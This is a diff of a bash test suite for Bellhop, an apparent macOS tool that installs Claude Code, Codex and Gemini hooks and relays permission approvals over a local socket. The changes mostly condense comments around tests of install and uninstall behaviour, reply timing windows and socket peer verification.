 check "harness-config/rules: Codex is started with app-server and nothing else" bash -c "[ \"\$(grep -c 'arguments = ' Sources/BellhopHook/CodexRPC.swift)\" = 1 ] && grep -q 'arguments = \\[\"app-server\"\\]' Sources/BellhopHook/CodexRPC.swift"
 rm -rf "${HCH:?}" "${HCX:?}" "${HS:?}" "${HP:?}"; rm -f "$T/app-mode" "$T/hc.all"
 
-# Await tests rely on BELLHOP_HOME, BELLHOP_APP_PATH and BELLHOP_AWAIT_ALARM, which only a debug
-# build honours. Refuse to run any await test against a binary that does not advertise debug
-# overrides so a release binary can never touch the real support directory's decide.sock.
+# Only a debug build honours the overrides await tests need. Refuse any other binary, so a release one
+# can never touch the real decide.sock.
 require_debug_test_overrides() {
   local bin="$1" probe_out="" rc=0
   probe_out="$("$bin" --probe-isolated-test-overrides </dev/null 2>/dev/null)" || rc=$?
@@ -2598,7 +2545,7 @@ def handle(c):
         hold(c)
     elif mode == "allowhold":    # a reply line, then never a close: held until the hook ends it
         c.sendall(b'{"d":"allow"}\n'); hold(c)
-    elif mode == "allowlate":    # a byte long after the old 100 ms drain
+    elif mode == "allowlate":    # a byte 0.5 s after the reply
         c.sendall(b'{"d":"allow"}\n'); time.sleep(0.5)
         try: c.sendall(b'x')
         except OSError: pass
@@ -2628,9 +2575,8 @@ start_fakeapp() {
 }
 stop_fakeapp() { kill "$FAKEAPP_PID" 2>/dev/null; wait "$FAKEAPP_PID" 2>/dev/null; FAKEAPP_PID=""; rm -f "$DSOCK"; }
 conns() { wc -l < "$DCONN" | tr -d ' '; }
-# A connection of the test's own that sends nothing and waits for the fake to close it. The fake
-# accepts in the order the connections were made, so every earlier one is in the log when this
-# returns, and this one is too.
+# Connects, sends nothing and waits for the close. The fake accepts in order, so every earlier
+# connection is logged when this returns, and this one too.
 conns_barrier() { python3 -I -c '
 import socket, sys
 s = socket.socket(socket.AF_UNIX, socket.SOCK_STREAM)
@@ -2676,8 +2622,8 @@ for mode in none garbage extra twice close spaced upper noeol huge allowdeny all
   await_as $mode codex-await
   check "codex-await, fake answers '$mode': stdout empty, exit 0" test $ARC -eq 0 -a -z "$AOUT"
 done
-# The reply counts only as one line followed by EOF. 'allowlate' sends its byte 500 ms in, past
-# the old 100 ms drain; 'allowhold' never closes, so the waiter must give up at its EOF window.
+# The reply counts only as one line followed by EOF. 'allowlate' sends one more byte 500 ms after
+# the line; 'allowhold' never closes, so the waiter must give up at its EOF window.
 await_as allowlate await
 check "await, fake answers 'allowlate' (byte after 500 ms): stdout empty, exit 0" test $ARC -eq 0 -a -z "$AOUT"
 await_as allowlate codex-await
@@ -2686,8 +2632,8 @@ await_as allowshut await
 check "await, fake answers allow then shutdown(SHUT_WR): exact allow JSON" test "$AOUT" = "$ALLOW_JSON" -a $ARC -eq 0
 await_as allowshut codex-await
 check "codex-await, fake answers allow then shutdown(SHUT_WR): exact allow JSON" test "$AOUT" = "$ALLOW_JSON" -a $ARC -eq 0
-# That an answer followed by EOF is taken without waiting out the window is the reply reader's,
-# proven by its unit tests with an unbounded window; the policy checks below pin the hook to it.
+# Unit tests of the reply reader prove EOF ends the wait early, and the checks named "policy:" below pin the
+# hook to that reader.
 echo allow > "$DMODE"
 out_ms=$(echo "$PERM" | BELLHOP_APP_PATH="$APP_PATH" run_timed "$T/o" "$HOOK" await)
 read -r _ closed_code <<<"$out_ms"
@@ -2695,21 +2641,17 @@ check "await, fake answers allow and closes: exact allow JSON, exit 0" test "$cl
 echo allowhold > "$DMODE"
 out_ms=$(echo "$PERM" | BELLHOP_APP_PATH="$APP_PATH" run_timed "$T/o" "$HOOK" await)
 set -- $out_ms
-# The fake holds the connection until the hook closes it, so the hook's own EOF window is the only
-# thing that ends this run, and it ends it with no answer. The lower bound proves the window was
-# waited out (it cannot fail through slowness); that it is the 2 s window and not a longer one is
-# the policy: checks below.
+# Only the hook's EOF window can end this run. The lower bound proves the window was waited out and cannot
+# fail through slowness. The checks named "policy:" below prove the window is 2 s and no longer.
 check "await, fake answers 'allowhold' (never closes): no answer at the 2 s EOF window (took $1 ms)" test "$2" = "0" -a ! -s "$T/o" -a "$1" -ge 1900
 echo allowhold > "$DMODE"
 out_ms=$(echo "$PERM" | BELLHOP_APP_PATH="$APP_PATH" run_timed "$T/o" "$HOOK" codex-await)
 set -- $out_ms
 check "codex-await, fake answers 'allowhold': no answer at the 2 s EOF window (took $1 ms)" test "$2" = "0" -a ! -s "$T/o" -a "$1" -ge 1900
 
-# The runs above show the window is at least 1.9 s and that the alarm override is honoured; they
-# cannot show which window or which alarm the hook uses, and no test can wait out either. So the
-# source lines that choose them are read: the default argument the waiter's reply read falls back
-# on, and the expressions that select the alarm. A literal in place of the constant, or the agent's
-# hook timeout in place of its self-alarm, changes those lines and fails here.
+# The timed runs cannot show which window or default alarm the hook uses: they bound the wait only from
+# below, and those that reach the alarm shorten it. So the source lines that choose them are read. A literal
+# in place of the constant, or the hook timeout as the alarm, fails.
 src_has() { python3 -I -c 'import re,sys;sys.exit(0 if re.search(sys.argv[2], open(sys.argv[1]).read(), re.M) else 1)' "$1" "$2"; }
 READER=Sources/BellhopSupport/ReplyReader.swift
 AWAIT=Sources/BellhopHook/Await.swift
@@ -2910,12 +2852,10 @@ unset APP_PATH_OVERRIDE
 # the contrary case (variable ignored in a real session) cannot be driven without the real home.
 
 echo "== await: a process that listens, forks and execs the expected binary (listener is not the answerer)"
-# The kernel names the last process to touch the listening socket as the peer, which stays the
-# process that called listen() while the child waits in select(). Here the parent listens, forks,
-# then execs the expected executable (same pid, so pid, uid, pid version and path all check out)
-# while the child keeps the socket and answers allow. Only the listener-holder check stops it.
-# The expected executable is a copy of cat reading a fifo it holds open itself, so it stays alive,
-# with no timer, until the test stops it by pid.
+# The kernel names the last process to touch the listening socket as the peer, and select() does not touch
+# it. Here the parent listens, forks, then execs the expected binary (a cat on a fifo, so it lives until
+# killed) while the child waits in select() and answers allow. The peer is therefore the parent, whose pid,
+# uid, pid version and path pass: only the listener-holder check stops it.
 cp /bin/cat "$T/expected-app"; codesign -s - -f "$T/expected-app" >/dev/null 2>&1
 mkfifo "$T/exec.gate"
 cat > "$T/execpeer.py" <<'PY'
@@ -2974,15 +2914,11 @@ done
 
 echo "== await: no app, dead socket, silence"
 stop_fakeapp
-# The hook must not wait when no app socket exists. The only thing it could wait on is its own
-# self-alarm (310 s for Claude, 130 s for Codex), and a hook that waited ends at that alarm with
-# exit 0 and no output, exactly as a correct one does. So each run is under its own run guard with a
-# 30 s silence limit, well below both alarms even when ticks run slow under load: a waiting hook
-# meets the guard first, which exits 124
-# and fails the check. A correct hook ends at once, so the limit is never near and a slow start is not
-# a failure. BELLHOP_AWAIT_ALARM is removed so that nothing can shorten the alarm below the limit.
-# The guard gives its command /dev/null as stdin, so the request is fed inside it.
-# guarded_await SUBCOMMAND: sets GOUT (stdout and stderr merged) and GRC.
+# A hook that wrongly waits with no app socket still ends at its self-alarm (310 s Claude, 130 s Codex) with exit 0
+# and no output, just like a correct one. A run guard with a 30 s silence limit fails it first (exit 124), and
+# BELLHOP_AWAIT_ALARM is unset so nothing can shorten the alarm below that limit. The guard gives its command
+# /dev/null as stdin, so the request is fed inside it. guarded_await SUBCOMMAND sets GOUT (stdout and stderr) and
+# GRC.
 guarded_await() {
   GOUT="$(env -u BELLHOP_AWAIT_ALARM BELLHOP_APP_PATH="$APP_PATH" PERM="$PERM" BELLHOP_TEST_HANG_SECONDS=30 \
     scripts/hang-guard.sh -- bash -c 'exec "$@" <<<"$PERM"' _ "$HOOK" "$1" 2>&1)"; GRC=$?
@@ -2999,19 +2935,16 @@ echo silent > "$DMODE"
 out_ms=$(echo "$PERM" | BELLHOP_APP_PATH="$APP_PATH" BELLHOP_AWAIT_ALARM=1 run_timed "$T/o" "$HOOK" await)
 set -- $out_ms
 check "fake never answers: exit 0 and stdout empty at the self-alarm" test "$2" = "0" -a ! -s "$T/o"
-# The lower bound proves the alarm was not skipped; which alarm the hook arms is the policy: checks.
+# The lower bound proves the alarm was not skipped. The checks named "policy:" above pin which alarm the
+# hook arms.
 check "fake never answers: it ended no sooner than the alarm, 1 s (took $1 ms)" test "$1" -ge 900
 echo silent > "$DMODE"
 out_ms=$(echo "$PERM" | BELLHOP_APP_PATH="$APP_PATH" BELLHOP_AWAIT_ALARM=1 run_timed "$T/o" "$HOOK" codex-await)
 set -- $out_ms
 check "codex-await never answered: exit 0 and stdout empty at the alarm" test "$2" = "0" -a ! -s "$T/o"
-# Delivery is checked apart from the alarm: the 1 s alarm above starts before the hook reads its
-# input, so on a starved machine it can fire before the request is sent. Here the alarm is the
-# default, and the run waits for the fake to record this run's own request, found by a session id
-# no earlier run used, so a late handler still writing an earlier request cannot stand in for it.
-# The hook is then stopped by its pid. If the hook ends without sending, the wait ends with it and
-# the check fails; if it hangs before sending, nothing is recorded and the run-level hang guard
-# stops the run in this section.
+# Delivery is checked apart, since on a starved machine the 1 s alarm can fire before the request is
+# sent. The default alarm applies here. With a fresh session id, a late write of an earlier request
+# cannot be taken for this one. A hook that hangs before sending is left to the run-level guard.
 PROBE_ID="s-delivery-$$-$RANDOM$RANDOM"
 PROBE_PERM="${PERM/s-await/$PROBE_ID}"
 echo silent > "$DMODE"
@@ -3050,9 +2983,8 @@ stop_fakeapp
 rm -rf "${SPOOL:?}"
 
 echo "== phone approval: Claude settings.json (install output unchanged, approve-install/-uninstall)"
-# Dictionary order is random per process; with a fixed hash seed the bytes are reproducible, so the
-# golden below (the output of the code before the approval hook existed, with the hook path masked)
-# can be compared byte for byte.
+# Dictionary order is random per process. With a fixed hash seed the bytes are reproducible, so
+# install's output, with the hook path masked, can be compared with the golden below byte for byte.
 export SWIFT_DETERMINISTIC_HASHING=1
 hookpath_in() { python3 -I -c "
 import json,sys
@@ -3309,14 +3241,12 @@ cp "$SETTINGS" "$T/s3.json"; backup_names > "$T/s3.names"
 check "approve-uninstall claude twice: exit 0, no byte changed, no new backup" bash -c "[ $rc -eq 0 ] && cmp -s '$SETTINGS' '$T/s3.json' && ls '$CLAUDE'/settings.json.bellhop-backup-* | cmp -s - '$T/s3.names'"
 unset SWIFT_DETERMINISTIC_HASHING
 
-# uninstall removes both, and nothing else of the user's.
 "$HOOK" approve-install claude >/dev/null 2>&1
 "$HOOK" uninstall >/dev/null 2>&1; rc=$?
 check "uninstall with an await entry: exit 0, both entries gone" test $rc -eq 0 -a "$(cmpj count "$SETTINGS")" = "0" -a "$(awaits "$SETTINGS")" = "0 "
 check "uninstall with an await entry: other hooks untouched" python3 -I -c "
 import json;assert json.load(open('$T/original.json'))==json.load(open('$SETTINGS'))"
 
-# approve-install on its own (no fast path installed), over user hooks.
 "$HOOK" approve-install claude >/dev/null 2>&1; rc=$?
 check "approve-install without the fast path: exit 0, one entry" test $rc -eq 0 -a "$(awaits "$SETTINGS")" = "1 PermissionRequest:320"
 "$HOOK" status >/dev/null 2>&1; rc=$?
@@ -3325,7 +3255,6 @@ check "approve-install without the fast path: status says not installed (exit 1)
 check "approve-uninstall claude: user content back exactly" python3 -I -c "
 import json;assert json.load(open('$T/original.json'))==json.load(open('$SETTINGS'))"
 
-# a missing settings.json, then an emptied hooks object
 rm -rf "${CLAUDE:?}"
 "$HOOK" approve-uninstall claude >/dev/null 2>&1; rc=$?
 check "approve-uninstall claude with no settings.json: exit 0, creates nothing" test $rc -eq 0 -a ! -e "$CLAUDE"
@@ -3334,7 +3263,6 @@ check "approve-install claude with no settings.json: creates it with one entry" 
 "$HOOK" approve-uninstall claude >/dev/null 2>&1
 check "approve-uninstall claude leaves no hooks key behind" python3 -I -c "import json;assert 'hooks' not in json.load(open('$SETTINGS'))"
 
-# lookalikes ending in ' await' are not ours; an old-path await entry is
 python3 -I - "$SETTINGS" <<'PY'
 import json, sys
 json.dump({"hooks": {"PermissionRequest": [{"hooks": [
@@ -3375,9 +3303,8 @@ rm -rf "${CLAUDE:?}"
 echo "== approval hook wording: no printed line says phone, exit codes unchanged"
 : > "$T/wording.all"
 HOOKREAL="$(python3 -I -c 'import os,sys;print(os.path.realpath(sys.argv[1]))' "$HOOK")"
-# wording RC EXPECTED cmd...: runs cmd; its whole stdout must equal EXPECTED line for line (the hook's
-# path is @HOOK@, settings.json @S@, hooks.json @H@) and it must exit RC. Everything the command prints,
-# stderr too, also goes into the "phone" sweep.
+# wording RC EXPECTED cmd...: cmd must exit RC with stdout equal to EXPECTED (@HOOK@, @S@ and @H@ stand
+# for the hook, settings.json and hooks.json). All its output, stderr too, goes into the "phone" sweep.
 wording() {
   local want="$1" exp="$2"; shift 2
   "$@" >"$T/wo" 2>"$T/we"; local rc=$?
@@ -3460,7 +3387,6 @@ check "codex-uninstall with an await entry: user hooks untouched" cmpj same "$HJ
 check "approve-install claude does not touch hooks.json" test "$(awaits "$HJ" ' codex-await')" = "0 "
 rm -rf "${CLAUDE:?}"
 
-# Claude's await and Codex's await are different entries: each uninstall strips only its own.
 "$HOOK" approve-install codex >/dev/null 2>&1
 python3 -I - "$HJ" <<'PY'
 import json, sys
@@ -3478,7 +3404,6 @@ for cmd in approve-install approve-uninstall; do
   check "corrupt hooks.json: $cmd codex leaves it untouched" cmp -s "$HJ" "$T/cx-broken.json"
 done
 
-# codex-install alone trusts an await entry that is already in hooks.json.
 rm -rf "$CX"; mkdir -p "$CX"; cp "$T/cx-seed.json" "$HJ"
 "$HOOK" approve-install codex >/dev/null 2>&1   # exit 4: no codex yet, so nothing is trusted
 : > "$TLOG"
@@ -3487,7 +3412,7 @@ check "trust stand-in: codex-install trusts the ten fast-path commands and the a
 check "trust stand-in: one of them is the codex-await command" test "$(grep -c "bellhop-hook' codex-await$" "$TLOG")" = "1"
 BELLHOP_CODEX="$T/fake-codex" "$HOOK" codex-status >"$T/o" 2>&1; rc=$?
 check "trust stand-in: codex-status exits 0 with the await entry trusted" test $rc -eq 0
-# With a stand-in app-server: trust covers the await entry and the fast path, exit follows the table.
+
 rm -rf "$CX"; mkdir -p "$CX"; cp "$T/cx-seed.json" "$HJ"
 : > "$TLOG"
 BELLHOP_CODEX="$T/fake-codex" "$HOOK" codex-install >/dev/null 2>&1
@@ -3555,7 +3480,6 @@ check "lifecycle: everything installed (Claude 13 + await + status line, Codex 1
 python3 -I "$T/ours.py" "$SETTINGS" "$AHR" > "$T/lc-claude.tsv"
 python3 -I "$T/ours.py" "$HJ" "$AHR" > "$T/lc-codex.tsv"
 
-# With the program there, the command is the program: stdin reaches it, and its output comes back.
 start_listener
 n=0
 while IFS=$'\t' read -r ev cmd; do
@@ -3613,16 +3537,11 @@ check "Claude quota file contains no per-session data" python3 -I -c 'import jso
 rm -f "$cost_marker"
 stop_listener
 
-# Runs `shell -c cmd` with the payload `producer...` prints on its stdin, merging stderr into stdout,
-# and returns the command's own exit status. A pipeline would also return the producer's status, and
-# a command that exits without reading stdin (every one here, once the program is gone) can close the
-# pipe before the producer writes: the producer then dies with SIGPIPE (141), or, when the runner
-# started the job with SIGPIPE ignored, printf fails with EPIPE (1). Which one lost the race varied
-# per run and per command, so CI failed on a single command now and then. A process substitution's
-# status never reaches this function's caller.
+# Runs `shell -c cmd` fed by producer, merging stderr, and returns cmd's status. Not a pipeline: cmd can
+# exit before the producer writes, which then fails with SIGPIPE (141) or EPIPE (1) and fails the pipeline.
 feed_cmd() { local shell="$1" cmd="$2"; shift 2; "$shell" -c "$cmd" 2>&1 < <("$@" 2>/dev/null); }
 # The producer is deliberately slow, so the command has already exited and closed its stdin when the
-# payload is written: the case the old pipeline lost at random. SIGPIPE ignored is how some runners start jobs.
+# payload is written: the case a plain pipeline loses at random. Some runners start jobs with SIGPIPE ignored.
 race_producer() { sleep 0.3; printf '{"hook_event_name":"Stop"}'; }
 out="$(trap '' PIPE; feed_cmd bash true race_producer)"; rc=$?
 check "feed_cmd: a command that never reads stdin exits 0 even when the payload is written after it exited" test $rc -eq 0 -a -z "$out"
@@ -3631,7 +3550,6 @@ check "feed_cmd: still returns the command's own non-zero status" test $rc -eq 3
 (trap '' PIPE; race_producer 2>/dev/null | bash -c true; exit "${PIPESTATUS[0]}") >/dev/null 2>&1; rc=$?
 check "feed_cmd: the plain pipeline it replaces does fail that way (the race is real)" test $rc -ne 0
 
-# The program is gone (brew uninstall). Every command is now a no-op: exit 0, no output, any shell.
 rm -f "$AH"
 for shell in sh bash zsh; do
   bad_runs=0
@@ -3685,7 +3603,7 @@ for ev, gs in d["hooks"].items():
 json.dump(trusted, open(sys.argv[4], "w"))
 PY
 cp "$SETTINGS" "$T/lc-old-claude.json"
-# Complete bare entries still work while the program is there: installed, and marked outdated.
+
 "$AH" status >"$T/o" 2>&1; rc=$?
 check "outdated: complete bare entries count as installed (13/13, exit 0)" bash -c "[ $rc -eq 0 ] && [ \"\$(head -1 '$T/o')\" = 'Bellhop hooks: 13/13 events installed' ]"
 check "outdated: ... and a second line says outdated" grep -q '^Bellhop hooks: outdated' "$T/o"
@@ -3697,7 +3615,7 @@ cp "$FSTATE" "$T/lc-fstate.json"; echo '{}' > "$FSTATE"
 BELLHOP_CODEX="$T/fake-codex" "$AH" codex-status >"$T/o" 2>&1; rc=$?
 check "outdated: bare Codex entries Codex does not trust: exit 2 (a real problem, not hidden)" bash -c "[ $rc -eq 2 ] && grep -q 'untrusted, outdated' '$T/o'"
 cp "$T/lc-fstate.json" "$FSTATE"
-# Partial and mixed installs are not 'outdated': they are counted by what is current, as before.
+
 cp "$SETTINGS" "$T/lc-bare-s.json"; cp "$HJ" "$T/lc-bare-h.json"
 python3 -I - "$SETTINGS" "$HJ" "$AHR" <<'PY'
 import json, sys
@@ -3856,7 +3774,6 @@ cp "$SETTINGS" "$T/lc-after-s.json"; cp "$HJ" "$T/lc-after-h.json"; backup_names
 "$AH" uninstall-all >"$T/o" 2>&1; rc=$?
 check "uninstall-all twice: exit 0, no byte changed, no new backup, nothing forgotten again" bash -c "[ $rc -eq 0 ] && cmp -s '$SETTINGS' '$T/lc-after-s.json' && cmp -s '$HJ' '$T/lc-after-h.json' && ls '$CLAUDE'/settings.json.bellhop-backup-* | cmp -s - '$T/lc-after-s.names' && ls '$HJ'.bellhop-backup-* | cmp -s - '$T/lc-after-h.names' && [ ! -s '$FORGET' ]"
 
-# The status line is only removed when it is Bellhop's.
 python3 -I - "$SETTINGS" <<'PY'
 import json, sys
 d = json.load(open(sys.argv[1])); d["statusLine"] = {"type": "command", "command": "~/bin/my-statusline.sh"}
@@ -3869,7 +3786,7 @@ check "uninstall-all: a status line of the user's own stays (exit 0, says so)" b
 import json
 d=json.load(open('$SETTINGS'));assert d['statusLine']=={'type':'command','command':'~/bin/my-statusline.sh'},d
 assert d['hooks']=={'Stop':[{'hooks':[{'type':'command','command':'echo mine-stop'}]}],'PreToolUse':json.load(open('$T/lc-user-claude.json'))['hooks']['PreToolUse'],'PermissionRequest':json.load(open('$T/lc-user-claude.json'))['hooks']['PermissionRequest']},d\""
-# ... and so is a bare (0.1.0) status line from this program.
+
 python3 -I - "$SETTINGS" "$AHR" <<'PY'
 import json, sys
 d = json.load(open(sys.argv[1])); d["statusLine"] = {"type": "command", "command": "'" + sys.argv[2] + "' statusline"}
@@ -3879,7 +3796,6 @@ PY
 check "uninstall-all: a bare 0.1.0 Bellhop status line goes too" bash -c "[ $rc -eq 0 ] && python3 -I -c \"
 import json;assert 'statusLine' not in json.load(open('$SETTINGS'))\""
 
-# No codex to ask: the hooks still go, the trust entries stay and the output says so.
 "$AH" codex-install >/dev/null 2>&1   # exit 4: no codex (BELLHOP_CODEX unset below)
 unset BELLHOP_CODEX
 cp "$T/lc-user-codex.json" "$HJ"
@@ -3890,9 +3806,8 @@ check "uninstall-all without codex: exit 0, hooks gone, user's Codex hooks kept"
 import json;assert json.load(open('$T/lc-user-codex.json'))==json.load(open('$HJ'))\""
 check "uninstall-all without codex: says the trust entries were left, forgot nothing" bash -c "grep -q 'Codex.s trust was left' '$T/o' && [ ! -s '$FORGET' ]"
 
-# A config that is not valid JSON is left alone and the other steps still run. It fails the command
-# only when its text mentions bellhop-hook (our hook may be stranded in it): a hand-edited or JSONC file
-# must not make `brew uninstall` fail.
+# Invalid JSON is left alone and fails the command only if it mentions bellhop-hook (our hook may be
+# stranded there). A hand-edited or JSONC file must not make `brew uninstall` fail.
 cp "$T/lc-user-codex.json" "$HJ"; BELLHOP_CODEX="$T/fake-codex" "$AH" codex-install >/dev/null 2>&1
 echo '{ this is not json' > "$SETTINGS"; cp "$SETTINGS" "$T/broken.json"
 "$AH" uninstall-all >"$T/o" 2>&1; rc=$?
@@ -3930,7 +3845,6 @@ if [ "$(id -u)" -ne 0 ]; then
   check "uninstall-all with an unreadable settings.json (mode 000): exit 1, says it could not read, file untouched" bash -c "[ $rc -eq 1 ] && grep -q 'Could not read' '$T/o' && cmp -s '$SETTINGS' '$T/ok-s.json'"
 fi
 
-# Nothing installed, nothing on disk: nothing is created.
 rm -rf "${CLAUDE:?}" "${CX:?}"
 "$AH" uninstall-all >"$T/o" 2>&1; rc=$?
 check "uninstall-all on a clean home: exit 0, creates no ~/.claude or ~/.codex" test $rc -eq 0 -a ! -e "$CLAUDE" -a ! -e "$CX"
@@ -3965,9 +3879,7 @@ unset BELLHOP_CODEX
 rm -rf "$T/app"
 
 echo "== trust follows position: a user's hook after Bellhop's is never moved or left untrusted"
-# Codex keys trust by <event>:<group>:<hook> position. Bellhop's entries sit in the middle of the
-# user's, trusted as 0.1.0 left them (bare form), with a user hook trusted before them, two after
-# them (one trusted, one never reviewed), and one after the phone-approval entry.
+# Codex keys trust by <event>:<group>:<hook> position, so user hooks sit before and after Bellhop's.
 cp "$HOOK" "$T/app/Contents/MacOS/bellhop-hook" 2>/dev/null || { mkdir -p "$T/app/Contents/MacOS"; cp "$HOOK" "$AH"; }
 rm -rf "${CX:?}"; mkdir -p "$CX"
 cat > "$T/tr-setup.py" <<'PY'
@@ -4260,7 +4172,6 @@ check "agy uninstall of a file that held only Bellhop's hook: exit 0, the file i
 "$HOOK" agy-status >/dev/null 2>&1; rc=$?
 check "agy status after uninstall: exit 1" test $rc -eq 1
 
-# A file with the user's hooks and another key: they come through install and uninstall exactly.
 rm -rf "$AG"; mkdir -p "$AG/config"
 cat > "$AGJ" <<'JSON'
 {
@@ -4319,7 +4230,6 @@ mutate other-path
 "$HOOK" agy-uninstall >/dev/null 2>&1
 check "agy uninstall removes Bellhop's named hook from another app path too" test "$(python3 -I "$T/agy.py" get "$AGJ" bellhop)" = "null"
 
-# A "bellhop" that is not ours: refused, kept, and never reported or removed as ours.
 SEEDS=(
   '{"bellhop":{"Stop":[{"type":"command","command":"echo mine"}]},"keep":1}'
   '{"bellhop":"mine"}'
@@ -4336,7 +4246,7 @@ for seed in "${SEEDS[@]}"; do
   "$HOOK" agy-uninstall >"$T/o" 2>&1; rc=$?
   check "agy name taken ($n): uninstall exits 0, file untouched" bash -c "[ $rc -eq 0 ] && grep -q 'No Bellhop hooks in' '$T/o' && cmp -s '$AGJ' '$T/ag-taken.json'"
 done
-# One of ours beside one that is not is not ours either.
+
 rm -rf "$AG"; "$HOOK" agy-install >/dev/null 2>&1
 python3 -I - "$AGJ" <<'PY'
 import json, sys
@@ -4349,7 +4259,6 @@ check "agy mixed handlers: install exits 6, file untouched" bash -c "[ $rc -eq 6
 "$HOOK" agy-uninstall >/dev/null 2>&1
 check "agy mixed handlers: uninstall leaves the file as it was" cmp -s "$AGJ" "$T/ag-taken.json"
 
-# An unreadable file is reported and left alone.
 rm -rf "$AG"; mkdir -p "$AG/config"
 echo '{ this is not json' > "$AGJ"; cp "$AGJ" "$T/ag-broken.json"
 for cmd in agy-install agy-uninstall agy-status; do
@@ -4372,7 +4281,7 @@ for cmd in agy-status agy-install agy-uninstall uninstall-all; do
 done
 chmod 600 "$AGJ"
 check "agy unreadable: the file and its folder are as they were (no backup, nothing removed)" bash -c "cmp -s '$AGJ' '$T/ag-installed.json' && [ \"\$(ls '$AG/config' | wc -l | tr -d ' ')\" = 1 ]"
-# A real install, cut off mid-JSON: it fails uninstall-all while the cut still holds the hook's path, not when it does not.
+
 rm -rf "$AG" "$T/.claude" "$T/.codex"; "$HOOK" agy-install >/dev/null 2>&1
 python3 -I - "$AGJ" "$T/ag-cut-with.json" "$T/ag-cut-without.json" <<'PY'
 import sys
@@ -4403,7 +4312,6 @@ out="$(sh -c "$GONE" <<<'{"conversationId":"ag-sh","hookEventName":"SessionStart
 check "agy installed command with the program gone: exit 0, silent" test $rc -eq 0 -a -z "$out"
 rm -rf "${SPOOL:?}"
 
-# uninstall-all takes Bellhop's named hook with the others, and only that.
 rm -rf "$AG" "$T/.claude" "$T/.codex"; mkdir -p "$AG/config"
 cp "$T/ag-seed.json" "$AGJ"
 "$HOOK" agy-install >/dev/null 2>&1
@@ -4425,7 +4333,6 @@ rm -rf "$AG"
 "$HOOK" uninstall-all >/dev/null 2>&1; rc=$?
 check "agy uninstall-all on a clean home: exit 0, creates no ~/.gemini" test $rc -eq 0 -a ! -e "$AG"
 
-# A symlinked hooks.json keeps its link; the backup sits beside the target.
 REAL="$T/dotfiles"; mkdir -p "$REAL" "$AG/config"
 cp "$T/ag-seed.json" "$REAL/hooks.json"
 ( cd "$AG/config" && ln -s ../../dotfiles/hooks.json hooks.json )
@@ -4434,14 +4341,13 @@ check "agy symlink: install exits 0 and hooks.json is still a link to the same t
 check "agy symlink: the target got the named hook, the backup is of the target beside it" bash -c "python3 -I '$T/agy.py' shape '$REAL/hooks.json' && cmp -s '$T/ag-seed.json' \"\$(ls '$REAL'/hooks.json.bellhop-backup-* | head -1)\" && ! ls '$AG'/config/hooks.json.bellhop-backup-* >/dev/null 2>&1"
 "$HOOK" agy-uninstall >/dev/null 2>&1
 check "agy symlink: uninstall keeps the link and cleans the target" test -L "$AGJ" -a "$(python3 -I "$T/agy.py" get "$REAL/hooks.json" bellhop)" = "null"
-# Only Bellhop's hook in a symlinked file: the link is never deleted through, the target is left as {}.
+
 echo '{}' > "$REAL/hooks.json"
 "$HOOK" agy-install >/dev/null 2>&1
 "$HOOK" agy-uninstall >"$T/o" 2>&1; rc=$?
 check "agy symlink, only Bellhop's hook: uninstall keeps the link and its target, now an empty object" bash -c "[ $rc -eq 0 ] && [ -L '$AGJ' ] && [ \"\$(readlink '$AGJ')\" = '../../dotfiles/hooks.json' ] && [ \"\$(tr -d ' \n' < '$REAL/hooks.json')\" = '{}' ]"
 rm -rf "${AG:?}" "${REAL:?}"
 
-# The file goes only when the result is exactly an empty object: any other key keeps it, as it was.
 for seed in '{"keep":1}' '{"other":{}}' '{"keep":null}'; do
   rm -rf "$AG"; mkdir -p "$AG/config"; printf '%s' "$seed" > "$AGJ"; cp "$AGJ" "$T/ag-keep.json"
   "$HOOK" agy-install >/dev/null 2>&1
@@ -4603,13 +4509,11 @@ check "agy.json holds nothing from the payload but the windows (no email, plan, 
 check "agy capture sends one usage ping for the agy agent" test "$(cat "$OUT")" = '{"kind":"usage","agent":"agy"}'
 check "agy capture leaves no temporary file in the usage folder" test "$(ls -A "$AGYUSAGE")" = agy.json
 
-# The same windows within a minute are not written again, and send no second ping.
 before="$(sum "$AGYFILE")"
 out="$(agyh agy-statusline <<<"$(agy_payload 0.75 0.5)" 2>&1)"; rc=$?
 check "agy repeat: exits 0 and prints nothing" test $rc -eq 0 -a -z "$out"
 check "agy repeat within a minute does not rewrite agy.json" test "$(sum "$AGYFILE")" = "$before"
 
-# Input that is not a usable payload changes nothing and still exits 0 with no output.
 agy_unchanged() {
   local name="$1" payload="$2"
   out="$(agyh agy-statusline <<<"$payload" 2>&1)"; rc=$?
@@ -4721,7 +4625,6 @@ check "agy status line: install does not touch Claude's settings" test ! -e "$AG
 agyh statusline-status >/dev/null 2>&1; rc=$?
 check "agy status line: Claude's status line still reads as absent (exit 1)" test $rc -eq 1
 
-# The command that install wrote runs the capture: it reads the payload and prints nothing.
 agycmd="$(python3 -I -c "import json;print(json.load(open('$AGYCFG'))['statusLine']['command'])")"
 rm -f "$AGYFILE"
 out="$(BELLHOP_HOME="$AGYHOME" sh -c "$agycmd" 2>&1 <<<"$(agy_payload 0.6 0.4)")"; rc=$?
@@ -4747,7 +4650,6 @@ check "agy status line: reinstall exits 0 and clears the disabled marker" test $
 agyh agy-statusline-install >/dev/null 2>&1; rc=$?
 check "agy status line: installing when already installed also clears a stale marker" test $rc -eq 0 -a ! -e "$AGYUSAGE/agy-disabled"
 
-# The user's other settings stay as they were, byte for meaning, and a backup comes first.
 cat > "$T/agy-seed.json" <<'JSON'
 {
   "permissions": {"allow": ["Bash(ls)"], "deny": []},
@@ -4777,7 +4679,6 @@ check "agy status line: uninstall leaves exactly the user's other keys" python3 
 import json
 assert json.load(open('$AGYCFG'))==json.load(open('$T/agy-seed.json'))"
 
-# Somebody else's status line is never replaced or removed.
 agy_custom() {
   local name="$1" body="$2"
   printf '%s' "$body" > "$AGYCFG"
@@ -4799,7 +4700,6 @@ agy_custom "ours without the stack flag" "{\"statusLine\":{\"type\":\"command\",
 agy_custom "Claude's command" "{\"statusLine\":{\"type\":\"command\",\"command\":$(python3 -I -c 'import json,sys;print(json.dumps(sys.argv[1]))' "${agycmd%agy-statusline}statusline"),\"stack_with_default\":true}}"
 agy_custom "not an object" '{"statusLine":"~/bin/my-status.sh"}'
 
-# A settings file that cannot be read as a JSON object is left exactly as it is.
 agy_unreadable() {
   local name="$1" body="$2"
   printf '%s' "$body" > "$AGYCFG"
@@ -4816,7 +4716,6 @@ agy_unreadable "broken JSON" '{"permissions": {'
 agy_unreadable "a JSON array" '[1,2]'
 agy_unreadable "plain text" 'not json'
 
-# A symlinked settings.json keeps its link; the file it points at is written.
 rm -f "$AGYCFG"; mkdir -p "$T/agy-dotfiles"
